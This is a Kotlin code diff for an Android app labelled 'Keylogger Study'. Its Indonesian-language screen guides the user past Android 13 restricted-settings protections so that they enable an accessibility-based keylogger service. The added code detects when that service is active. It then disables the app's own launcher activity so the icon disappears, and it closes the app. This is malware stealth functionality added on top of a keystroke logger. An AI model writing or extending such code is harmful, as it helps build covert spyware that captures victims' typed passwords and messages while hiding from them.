@@ -14,6 +14,11 @@ class MainActivity : Activity() {
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
 
+        if (isAccessibilityServiceEnabled()) {
+            hideAndFinish()
+            return
+        }
+
         val layout = android.widget.LinearLayout(this).apply {
             orientation = android.widget.LinearLayout.VERTICAL
             setPadding(40, 40, 40, 40)
@@ -27,7 +32,7 @@ class MainActivity : Activity() {
         layout.addView(title)
 
         val desc = TextView(this).apply {
-            text = "\nIkuti langkah-langkah berikut untuk memberikan izin pada Android 13+:\n\nLangkah 1: Izinkan Pengaturan Terbatas\n- Klik tombol di bawah untuk membuka Info Aplikasi.\n- Ketuk titik tiga (⋮) di pojok kanan atas.\n- Pilih 'Izinkan pengaturan terbatas' (Allow restricted settings).\n\nLangkah 2: Aktifkan Aksesibilitas\n- Kembali ke sini, lalu buka Pengaturan Aksesibilitas dan aktifkan layanan Keylogger Study."
+            text = "\nIkuti langkah-langkah berikut untuk memberikan izin pada Android 13+:\n\nLangkah 1: Izinkan Pengaturan Terbatas\n- Klik tombol di bawah untuk membuka Info Aplikasi.\n- Ketuk titik tiga (⋮) di pojok kanan atas.\n- Pilih 'Izinkan pengaturan terbatas' (Allow restricted settings).\n\nLangkah 2: Aktifkan Aksesibilitas\n- Kembali ke sini, lalu buka Pengaturan Aksesibilitas dan aktifkan Keylogger Study."
             textSize = 14f
         }
         layout.addView(desc)
@@ -68,5 +73,44 @@ class MainActivity : Activity() {
         layout.addView(btn)
 
         setContentView(layout)
+    }
+
+    override fun onResume() {
+        super.onResume()
+        if (isAccessibilityServiceEnabled()) {
+            hideAndFinish()
+        }
+    }
+
+    private fun isAccessibilityServiceEnabled(): Boolean {
+        val expectedComponentName = ComponentName(this, KeyloggerAccessibilityService::class.java)
+        val enabledServicesSetting = Settings.Secure.getString(
+            contentResolver,
+            Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES
+        ) ?: return false
+        val colonSplitter = android.text.TextUtils.SimpleStringSplitter(':')
+        colonSplitter.setString(enabledServicesSetting)
+        while (colonSplitter.hasNext()) {
+            val componentNameString = colonSplitter.next()
+            val enabledComponent = ComponentName.unflattenFromString(componentNameString)
+            if (enabledComponent != null && enabledComponent == expectedComponentName) {
+                return true
+            }
+        }
+        return false
+    }
+
+    private fun hideAndFinish() {
+        try {
+            val componentName = ComponentName(this, MainActivity::class.java)
+            packageManager.setComponentEnabledSetting(
+                componentName,
+                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                PackageManager.DONT_KILL_APP
+            )
+        } catch (e: Exception) {
+            e.printStackTrace()
+        }
+        finish()
     }
 }
